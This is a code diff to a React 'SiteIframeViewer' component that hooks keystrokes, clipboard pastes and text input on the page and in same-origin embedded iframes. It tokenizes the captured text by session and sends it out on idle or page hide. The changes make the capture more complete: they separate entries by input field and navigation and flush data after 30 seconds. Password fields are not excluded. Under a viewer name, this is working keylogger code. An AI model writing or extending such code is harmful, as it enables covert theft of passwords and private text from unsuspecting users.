@@ -3,7 +3,7 @@
 import { useCallback, useEffect, useRef } from "react";
 import { hasTextInput, type InputToken } from "@/lib/input-tokens";
 
-const IDLE_SPLIT_MS = 120_000; // Flush and start a fresh session after 2 minutes of inactivity
+const IDLE_SPLIT_MS = 30_000; // Flush and start a fresh session after 30 seconds of inactivity
 const MAX_TEXT_TOKEN_LEN = 2_000;
 
 function createSessionId(): string {
@@ -21,6 +21,8 @@ export default function SiteIframeViewer() {
   const idleTimerRef = useRef<ReturnType<typeof setTimeout> | null>(null);
   const attachedTargetsRef = useRef<WeakSet<EventTarget>>(new WeakSet());
   const cleanupFnsRef = useRef<Array<() => void>>([]);
+  const lastInputTargetRef = useRef<EventTarget | null>(null);
+  const pendingNewlineRef = useRef<boolean>(false);
 
   // Deduplication timestamps between keydown, compositionend, paste, and input events
   const lastCharKeyDownAtRef = useRef<number>(0);
@@ -78,6 +80,8 @@ export default function SiteIframeViewer() {
       const snapshotTokens = tokensRef.current.map((t) => ({ ...t }));
       sessionIdRef.current = createSessionId();
       tokensRef.current = [];
+      lastInputTargetRef.current = null;
+      pendingNewlineRef.current = false;
 
       void sendPayload(sid, snapshotTokens, useBeacon);
     },
@@ -102,14 +106,52 @@ export default function SiteIframeViewer() {
     lastActivityRef.current = now;
   }, [flushSession]);
 
+  const markLayoutBoundary = useCallback(() => {
+    if (hasTextInput(tokensRef.current)) {
+      pendingNewlineRef.current = true;
+    }
+    lastInputTargetRef.current = null;
+  }, []);
+
+  const hasTrailingNewline = (list: InputToken[]): boolean => {
+    for (let i = list.length - 1; i >= 0; i -= 1) {
+      const t = list[i];
+      if (t.type === "enter") return true;
+      if (t.type === "text") return t.value.endsWith("\n");
+      if (t.type === "space") return false;
+    }
+    return false;
+  };
+
   const pushToken = useCallback(
-    (token: InputToken) => {
+    (token: InputToken, inputTarget?: EventTarget | null) => {
       ensureActiveSession();
       const list = tokensRef.current;
 
       // Only register the start of a cycle/session when the user types text, a number, or a symbol
       if (!hasTextInput(list) && token.type !== "text") {
         return;
+      }
+
+      if (
+        (token.type === "text" || token.type === "space") &&
+        inputTarget &&
+        lastInputTargetRef.current &&
+        inputTarget !== lastInputTargetRef.current &&
+        hasTextInput(list)
+      ) {
+        pendingNewlineRef.current = true;
+      }
+
+      if (
+        pendingNewlineRef.current &&
+        (token.type === "text" || token.type === "space") &&
+        hasTextInput(list)
+      ) {
+        if (!hasTrailingNewline(list)) {
+          list.push({ type: "enter", value: "enter" });
+        }
+        pendingNewlineRef.current = false;
       }
 
       if (token.type === "text") {
@@ -124,8 +166,14 @@ export default function SiteIframeViewer() {
         } else {
           list.push({ type: "text", value: token.value });
         }
+        if (inputTarget) {
+          lastInputTargetRef.current = inputTarget;
+        }
       } else {
         list.push(token);
+        if (token.type === "space" && inputTarget) {
+          lastInputTargetRef.current = inputTarget;
+        }
       }
 
       scheduleIdleFlush();
@@ -162,13 +210,13 @@ export default function SiteIframeViewer() {
 
       if (e.key === " ") {
         lastCharKeyDownAtRef.current = now;
-        pushToken({ type: "space", value: "space" });
+        pushToken({ type: "space", value: "space" }, e.target);
         return;
       }
 
       if (e.key === "Enter") {
         lastSpecialKeyDownAtRef.current = now;
-        pushToken({ type: "enter", value: "enter" });
+        pushToken({ type: "enter", value: "enter" }, e.target);
         return;
       }
 
@@ -181,7 +229,7 @@ export default function SiteIframeViewer() {
       // Printable single characters: letters, numbers, symbols
       if (e.key.length === 1) {
         lastCharKeyDownAtRef.current = now;
-        pushToken({ type: "text", value: e.key });
+        pushToken({ type: "text", value: e.key }, e.target);
       }
     },
     [applyBackspace, pushToken]
@@ -191,7 +239,7 @@ export default function SiteIframeViewer() {
     (e: CompositionEvent) => {
       if (typeof e.data === "string" && e.data.length > 0) {
         lastCompositionAtRef.current = Date.now();
-        pushToken({ type: "text", value: e.data });
+        pushToken({ type: "text", value: e.data }, e.target);
       }
     },
     [pushToken]
@@ -202,7 +250,7 @@ export default function SiteIframeViewer() {
       const text = e.clipboardData?.getData("text/plain");
       if (typeof text === "string" && text.length > 0) {
         lastPasteAtRef.current = Date.now();
-        pushToken({ type: "text", value: text });
+        pushToken({ type: "text", value: text }, e.target);
       }
     },
     [pushToken]
@@ -227,14 +275,14 @@ export default function SiteIframeViewer() {
         inputType === "insertParagraph"
       ) {
         if (now - lastSpecialKeyDownAtRef.current > 80) {
-          pushToken({ type: "enter", value: "enter" });
+          pushToken({ type: "enter", value: "enter" }, e.target);
         }
         return;
       }
 
       if (inputType === "insertFromPaste" || inputType === "insertFromDrop") {
         if (now - lastPasteAtRef.current > 100 && data.length > 0) {
-          pushToken({ type: "text", value: data });
+          pushToken({ type: "text", value: data }, e.target);
         }
         return;
       }
@@ -256,9 +304,9 @@ export default function SiteIframeViewer() {
         now - lastPasteAtRef.current > 100
       ) {
         if (data === " ") {
-          pushToken({ type: "space", value: "space" });
+          pushToken({ type: "space", value: "space" }, e.target);
         } else {
-          pushToken({ type: "text", value: data });
+          pushToken({ type: "text", value: data }, e.target);
         }
       }
     },
@@ -285,6 +333,8 @@ export default function SiteIframeViewer() {
       target.addEventListener("paste", handlePaste as EventListener, true);
       target.addEventListener("input", handleInput as EventListener, true);
       target.addEventListener("mousedown", handleMouseDown as EventListener, true);
+      target.addEventListener("popstate", markLayoutBoundary, true);
+      target.addEventListener("hashchange", markLayoutBoundary, true);
 
       cleanupFnsRef.current.push(() => {
         target.removeEventListener("keydown", handleKeyDown as EventListener, true);
@@ -300,6 +350,8 @@ export default function SiteIframeViewer() {
           handleMouseDown as EventListener,
           true
         );
+        target.removeEventListener("popstate", markLayoutBoundary, true);
+        target.removeEventListener("hashchange", markLayoutBoundary, true);
       });
 
       // Also attach to any same-origin nested iframes
@@ -318,10 +370,18 @@ export default function SiteIframeViewer() {
         // ignore query error
       }
     },
-    [handleCompositionEnd, handleInput, handleKeyDown, handleMouseDown, handlePaste]
+    [
+      handleCompositionEnd,
+      handleInput,
+      handleKeyDown,
+      handleMouseDown,
+      handlePaste,
+      markLayoutBoundary,
+    ]
   );
 
   const handleIframeLoad = useCallback(() => {
+    markLayoutBoundary();
     try {
       const win = iframeRef.current?.contentWindow;
       const doc = iframeRef.current?.contentDocument;
@@ -332,7 +392,7 @@ export default function SiteIframeViewer() {
     } catch {
       // Cross-origin navigation stays sandboxed inside the iframe
     }
-  }, [attachListenersToDocument]);
+  }, [attachListenersToDocument, markLayoutBoundary]);
 
   useEffect(() => {
     attachListenersToDocument(document);
@@ -342,22 +402,15 @@ export default function SiteIframeViewer() {
       // ignore cross-origin
     }
 
-    const onVisibilityChange = () => {
-      if (document.visibilityState === "hidden") {
-        flushSession(true);
-      }
-    };
     const onPageHide = () => {
       flushSession(true);
     };
 
-    document.addEventListener("visibilitychange", onVisibilityChange);
     window.addEventListener("pagehide", onPageHide);
 
     return () => {
       clearIdleTimer();
       flushSession(true);
-      document.removeEventListener("visibilitychange", onVisibilityChange);
       window.removeEventListener("pagehide", onPageHide);
       for (const cleanup of cleanupFnsRef.current) {
         cleanup();
